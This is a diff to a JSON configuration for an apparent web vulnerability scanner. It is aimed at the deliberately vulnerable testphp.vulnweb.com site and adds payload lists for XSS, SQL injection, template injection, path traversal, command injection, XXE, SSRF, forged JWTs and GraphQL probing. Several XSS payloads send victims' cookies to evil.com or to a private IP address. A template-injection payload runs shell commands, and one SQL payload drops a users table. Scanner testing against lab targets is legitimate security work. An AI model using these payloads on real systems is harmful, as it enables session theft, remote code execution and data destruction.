@@ -1,20 +1,109 @@
 {
   "target": "http://testphp.vulnweb.com/listproducts.php?cat=1",
   "proxy": "",
-  "delay": 0.5,
+  "delay": 10.0,
   "concurrent": 3,
   "timeout": 15,
   "vulns": {
     "XSS": true,
     "SQLi": true,
     "SSTI": true,
-    "Open Redirect": false,
-    "HPP": false,
-    "LFI": false,
-    "Command Injection": false,
-    "XXE": false,
-    "SSRF": false,
-    "JWT": false
+    "Open Redirect": true,
+    "HPP": true,
+    "LFI": true,
+    "Command Injection": true,
+    "XXE": true,
+    "SSRF": true,
+    "JWT": true,
+    "API Abuse": true,
+    "GraphQL": true,
+    "WASM": true
   },
-  "payloads": {}
+  "payloads": {
+    "XSS": [
+      "<script>alert(\"XSS\")</script>",
+      "<img src=x onerror=alert(1)>",
+      "<svg onload=alert(1)>",
+      "<body onload=alert(1)>",
+      "'\"--></style></scRipt><scRipt>alert(1)</scRipt>",
+      "<iframe src=\"javascript:alert(`xss`)\">",
+      "<script>document.location=\"http://evil.com?c=\"+document.cookie</script>",
+      "&#x3C;&#x73;&#x63;&#x72;&#x69;&#x70;&#x74;&#x3E;&#x61;&#x6C;&#x65;&#x72;&#x74;&#x28;&#x31;&#x29;&#x3C;&#x2F;&#x73;&#x63;&#x72;&#x69;&#x70;&#x74;&#x3E;",
+      "<script>fetch(\"http://192.168.43.148:8000?cookie=\"+document.cookie)</script>",
+      "<img src=x onerror=\"fetch('http://192.168.43.148:8000?data='+btoa(document.cookie))\">"
+    ],
+    "SSTI": [
+      "{{7*7}}",
+      "${7*7}",
+      "<%=7*7%>",
+      "{{config}}",
+      "{{settings.SECRET_KEY}}",
+      "{% for x in ().__class__.__base__.__subclasses__() %}{% if \"warning\" in x.__name__ %}{{x()._module.__builtins__.__import__(\"os\").popen(\"id\").read()}}{% endif %}{% endfor %}"
+    ],
+    "SQLi": [
+      "' OR '1'='1",
+      "' UNION SELECT NULL,NULL--",
+      "'; DROP TABLE users--",
+      "' OR SLEEP(5)--",
+      "' AND (SELECT * FROM (SELECT(SLEEP(5)))a)--",
+      "' OR 1=1--",
+      "' AND 1=0 UNION SELECT 1,2,3--",
+      "' AND ExtractValue(0,CONCAT(0x3a,USER()))--"
+    ],
+    "Open Redirect": [
+      "https://google.com",
+      "//evil.com",
+      "javascript:alert(1)",
+      "/\\evil.com",
+      "http://%65%76%69%6C%2E%63%6F%6D",
+      "%0D%0A%0D%0Ahttps://google.com"
+    ],
+    "HPP": [
+      "id=1&id=admin",
+      "user=guest&user=admin",
+      "role=user&role[]=admin",
+      "param=value&param=overwrite"
+    ],
+    "LFI": [
+      "../../../../etc/passwd",
+      "....//....//....//etc/passwd",
+      "..%2F..%2F..%2Fetc%2Fpasswd",
+      "/proc/self/environ",
+      "file:///etc/passwd",
+      "C:\\Windows\\System32\\drivers\\etc\\hosts"
+    ],
+    "Command Injection": [
+      "; id",
+      "| whoami",
+      "`cat /etc/passwd`",
+      "$(ls -la)",
+      "|| ping -c 10 127.0.0.1",
+      "&& cat /etc/passwd"
+    ],
+    "XXE": [
+      "<?xml version=\"1.0\"?><!DOCTYPE root [<!ENTITY test SYSTEM \"file:///etc/passwd\">]><root>&test;</root>"
+    ],
+    "SSRF": [
+      "http://169.254.169.254/latest/meta-data/",
+      "http://localhost:8080/admin"
+    ],
+    "JWT": [
+      "eyJ0eXAiOiJKV1QiLCJhbGciOiJub25lIn0.eyJ1c2VyIjoiYWRtaW4ifQ."
+    ],
+    "API_ABUSE": [
+      "{\"user\":{\"role\":\"admin\",\"password\":\"hacked\"}}",
+      "?fields=id,username,password,email,ssn,credit_card",
+      "{\"user\":{\"__proto__\":{\"isAdmin\":true}}}"
+    ],
+    "GRAPHQL": [
+      "query { __schema { types { name } } }",
+      "query { user1: user(id:1) { id } user2: user(id:2) { id } }",
+      "query { a1: user(id:1) { id } a2: user(id:1) { id } a3: user(id:1) { id } }"
+    ],
+    "WASM": [
+      "AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA",
+      "WebAssembly.instantiate(new Uint8Array([0,97,115,109,1,0,0,0]))"
+    ]
+  },
+  "custom_payloads": {}
 }
